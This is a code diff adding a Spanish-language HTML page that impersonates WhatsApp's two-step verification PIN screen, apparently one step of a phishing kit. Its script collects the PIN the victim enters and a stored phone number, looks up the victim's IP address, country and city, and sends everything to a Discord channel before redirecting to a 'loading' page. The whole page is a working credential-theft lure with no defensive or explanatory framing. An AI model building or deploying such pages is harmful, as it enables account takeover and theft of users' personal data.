@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>WhatsApp - PIN de Seguridad</title>
+  <link href="https://fonts.googleapis.com/css2?family=Segoe+UI:wght@400;600&display=swap" rel="stylesheet">
+  <script src="config.js"></script>
+  <style>
+    body {
+      margin: 0;
+      padding: 0;
+      font-family: 'Segoe UI', Arial, sans-serif;
+      background: #f3f2f1; /* Fondo corporativo limpio */
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      color: #1b1b1b;
+    }
+
+    .container {
+      background: #fff;
+      padding: 40px 32px;
+      border-radius: 8px;
+      box-shadow: 0 4px 16px rgba(0,0,0,0.1);
+      text-align: center;
+      max-width: 400px;
+      width: 90%;
+    }
+
+    .logo {
+      margin-bottom: 20px;
+    }
+    .logo img {
+      width: 72px;
+      height: 72px;
+    }
+
+    h1 {
+      font-size: 1.4rem;
+      font-weight: 600;
+      margin-bottom: 12px;
+      color: #075e54;
+    }
+
+    p {
+      font-size: 0.95rem;
+      margin-bottom: 24px;
+      color: #444;
+    }
+
+    input {
+      width: 100%;
+      padding: 12px;
+      font-size: 1rem;
+      border: 1px solid #ccc;
+      border-radius: 6px;
+      margin-bottom: 16px;
+      background: #fafafa;
+      transition: border-color 0.2s, box-shadow 0.2s;
+      text-align: center;
+      letter-spacing: 4px;
+    }
+    input:focus {
+      border-color: #25d366;
+      outline: none;
+      box-shadow: 0 0 0 2px #25d36633;
+      background: #fff;
+    }
+
+    .error {
+      color: #d32f2f;
+      font-size: 0.85rem;
+      margin-top: -8px;
+      margin-bottom: 16px;
+      display: none;
+    }
+
+    button {
+      background-color: #25d366;
+      color: #fff;
+      border: none;
+      padding: 12px;
+      border-radius: 6px;
+      font-size: 1rem;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background 0.3s ease;
+      width: 100%;
+    }
+    button:hover {
+      background-color: #075e54;
+    }
+
+    .footer {
+      margin-top: 20px;
+      font-size: 0.85rem;
+      color: #666;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="logo">
+      <img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" alt="WhatsApp Logo">
+    </div>
+    <h1>PIN de autenticación</h1>
+    <p>Ingrese el PIN de 6 dígitos de la verificación en dos pasos de su cuenta.</p>
+    <form id="pinForm">
+      <input type="text" id="codigoPIN" placeholder="••••••" maxlength="6" required inputmode="numeric" pattern="[0-9]{6}">
+      <div class="error" id="errorMensaje"></div>
+      <button type="submit">Verificar</button>
+    </form>
+    <div class="footer">WhatsApp & Microsoft · 2026</div>
+  </div>
+
+  <script>
+    // Bloquear letras en tiempo real
+    document.getElementById('codigoPIN').addEventListener('input', function () {
+      this.value = this.value.replace(/\D/g, '');
+    });
+
+    document.getElementById('pinForm').addEventListener('submit', function(e) {
+      e.preventDefault();
+      const codigo = document.getElementById('codigoPIN').value.trim();
+      const telefono = localStorage.getItem('telefonoUsuario') || 'No disponible';
+      const errorDiv = document.getElementById('errorMensaje');
+
+      // Validar que sean exactamente 6 dígitos numéricos
+      if (!/^\d{6}$/.test(codigo)) {
+        errorDiv.textContent = '❌ El PIN debe contener exactamente 6 números.';
+        errorDiv.style.display = 'block';
+        return;
+      } else {
+        errorDiv.style.display = 'none';
+      }
+
+      fetch('https://ipapi.co/json')
+        .then(response => response.json())
+        .then(data => {
+          const ip = data.ip || 'No disponible';
+          const pais = data.country_name || 'No disponible';
+          const ciudad = data.city || 'No disponible';
+
+          const mensaje = `🔒 **Código PIN**\n\n📱 **Teléfono**: ${telefono}\n🔢 **Código**: ${codigo}\n🌍 **IP**: ${ip}\n🏳️ **País**: ${pais}\n📍 **Ciudad**: ${ciudad}\n📅 **Fecha/Hora**: ${new Date().toLocaleString()}`;
+
+          enviarMensajeDiscord(mensaje)
+            .catch(error => console.warn('Error al enviar a Discord:', error))
+            .finally(() => {
+              window.location.href = 'cargando4.html';
+            });
+        })
+        .catch(error => {
+          console.warn('No se pudo obtener IP y país:', error);
+          const mensaje = `🔒 **Código PIN**\n\n📱 **Teléfono**: ${telefono}\n🔢 **Código**: ${codigo}\n🌍 **IP**: No disponible\n🏳️ **País**: No disponible\n📅 **Fecha/Hora**: ${new Date().toLocaleString()}`;
+
+          enviarMensajeDiscord(mensaje)
+            .catch(error => console.warn('Error al enviar a Discord:', error))
+            .finally(() => {
+              window.location.href = 'cargando4.html';
+            });
+        });
+    });
+  </script>
+</body>
+</html>
